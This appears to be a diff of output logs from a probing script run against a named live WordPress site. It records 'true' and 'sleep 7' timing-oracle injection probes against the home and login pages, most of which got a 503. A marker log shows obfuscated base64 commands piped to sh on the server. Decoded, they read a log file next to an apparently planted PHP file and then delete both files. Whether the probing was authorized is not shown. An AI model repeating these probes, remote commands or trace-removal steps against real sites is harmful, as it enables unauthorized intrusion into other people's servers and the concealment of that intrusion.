@@ -1,46 +1,93 @@
 == date ==
-Sun Dec 13 13:15:13 UTC 2026
-== egress ip ==
-20.83.228.65
-== static marker fetch ==
-marker HTTP 200 size=1138807 elapsed=0.610152 ip=65.181.116.251
-== timing oracle: true ==
-true HTTP 503 size=807 elapsed=0.241345 ip=65.181.116.251
-== timing oracle: sleep 7 ==
-sleep HTTP 503 size=807 elapsed=0.312940 ip=65.181.116.251
-== body true (first 3000) ==
+Sun Dec 13 13:18:03 UTC 2026
+== egress ==
+172.210.135.149
+--- home
+HTTP 200 size=140716 elapsed=0.260830 ip=65.181.116.251
+body-head:
+<!DOCTYPE html><html lang="en-US" prefix="og: https://ogp.me/ns#"><head><script data-no-optimize="1">var litespeed_docref=sessionStorage.getItem("litespeed_docref");litespeed_docref&&(Object.defineProperty(document,"referrer",{get:function(){return litespeed_docref}}),sessionStorage.removeItem("litespeed_docref"));</script><meta charset="UTF-8"><meta name="viewport" content="width=device-width, in
+--- home_true
+HTTP 503 size=807 elapsed=0.241673 ip=65.181.116.251
+body-head:
 <!DOCTYPE html>
 <html style="height:100%">
 <head>
 <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
 <title> 503 Service Unavailable
 </title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
-<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;">
-<div style="height:auto; min-height:100%; ">     <div style="text-align: center; width:800px; margin-left: -400px; position:absolute; top: 30%; left:50%;">
-        <h1 style="margin:0; font-size:150px; line-height:150px; font-weight:bold;">503</h1>
-<h2 style="margin-top:20px;font-size: 30px;">Service Unavailable
-</h2>
-<p>The server is temporarily busy, try again later!</p>
-</div></div></body></html>
-
-== body sleep (first 3000) ==
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+--- home_sleep
+HTTP 503 size=807 elapsed=0.154114 ip=65.181.116.251
+body-head:
 <!DOCTYPE html>
 <html style="height:100%">
 <head>
 <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
 <title> 503 Service Unavailable
 </title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
-<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;">
-<div style="height:auto; min-height:100%; ">     <div style="text-align: center; width:800px; margin-left: -400px; position:absolute; top: 30%; left:50%;">
-        <h1 style="margin:0; font-size:150px; line-height:150px; font-weight:bold;">503</h1>
-<h2 style="margin-top:20px;font-size: 30px;">Service Unavailable
-</h2>
-<p>The server is temporarily busy, try again later!</p>
-</div></div></body></html>
-
-== marker tail (last 800) ==
-marker 2026-12-13T08:39:29+00:00 uid=1147 cmd=echo Y2F0IC9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS9pNjEyMy5sb2cgMj4vZGV2L251bGwgfCB0YWlsIC0yMDsgZWNobyBMT0dFTkQ= | base64 -d | sh
-marker 2026-12-13T08:39:56+00:00 uid=1147 cmd=echo Y2F0IC9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS9pNjEyMy5sb2cgMj4vZGV2L251bGwgfCB0YWlsIC01OyBlY2hvIExPR0VORA== | base64 -d | sh
-marker 2026-12-13T08:40:25+00:00 uid=1147 cmd=echo Y2F0IC9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS9pNjEyMy5sb2cgMj4vZGV2L251bGwgfCB0YWlsIC02OyBlY2hvIExPR0VORA== | base64 -d | sh
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+--- idx_true
+HTTP 503 size=807 elapsed=0.164089 ip=65.181.116.251
+body-head:
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+--- wplogin_noparam
+HTTP 200 size=12141 elapsed=0.154488 ip=65.181.116.251
+body-head:
+<!DOCTYPE html>
+	<html lang="en-US">
+	<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+	<title>Log In &lsaquo; Conor Martin &#8212; WordPress</title>
+	<meta name='robots' content='max-image-preview:large, noindex, noarchive' />
+<link rel='dns-prefetch' href='//www.googletagmanager.com' />
+<script id="jquery-core-js" src="https://conormartin.com/wp-includes/js/jquery/jq
+--- wplogin_true_ua
+HTTP 503 size=807 elapsed=0.210564 ip=65.181.116.251
+body-head:
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+--- wplogin_sleep_ua
+HTTP 503 size=807 elapsed=0.154822 ip=65.181.116.251
+body-head:
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+--- http_home_true
+HTTP 503 size=807 elapsed=0.088362 ip=65.181.116.251
+body-head:
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+--- sample_page_true_ua
+HTTP 503 size=807 elapsed=0.147286 ip=65.181.116.251
+body-head:
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;
+== marker tail after triggers ==
+echo Y2F0IC9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS9pNjEyMy5sb2cgMj4vZGV2L251bGwgfCB0YWlsIC02OyBlY2hvIExPR0VORA== | base64 -d | sh
 marker 2026-12-13T08:44:12+00:00 uid=1147 cmd=echo cm0gLWYgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzbC5waHAgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzLmxvZzsgbHMgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzKiAyPiYxOyBlY2hvIENMRUFORUQ= | base64 -d | sh
 
